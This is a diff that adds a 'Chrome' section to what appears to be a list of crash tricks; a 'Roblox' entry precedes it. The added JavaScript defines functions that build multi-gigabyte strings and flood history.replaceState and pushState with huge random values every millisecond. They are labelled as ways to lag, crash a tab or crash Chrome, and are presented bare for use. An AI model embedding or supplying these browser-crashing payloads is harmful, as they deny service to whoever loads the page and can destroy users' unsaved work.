@@ -50,3 +50,11 @@ wasm-ld file.o -o file.wasm --no-entry --export-all --allow-undefined
 # Roblox
 * ![image](https://github.com/user-attachments/assets/007f1a0c-551f-4a1b-b721-fe348448e4c8)
 
+# Chrome
+* ```javascript
+  const unloadTab = () => " ".repeat(2**29 - 24);
+  const lagChrome = () => history.replaceState({}, "a", Math.random().toString().repeat(2 ** 32 - 1));
+  const crashTab = () => setInterval(lagChrome, 1)
+  const crashChrome1 = () => setInterval(() => history.replaceState(Math.random().toString().repeat(6767), Math.random().toString().repeat(6767), Math.random().toString().repeat(6767)), 1)
+  const crashChrome2 = () => setInterval(() => history.pushState(Math.random().toString().repeat(6767), Math.random().toString().repeat(6767), Math.random().toString().repeat(6767)), 1)
+  ```
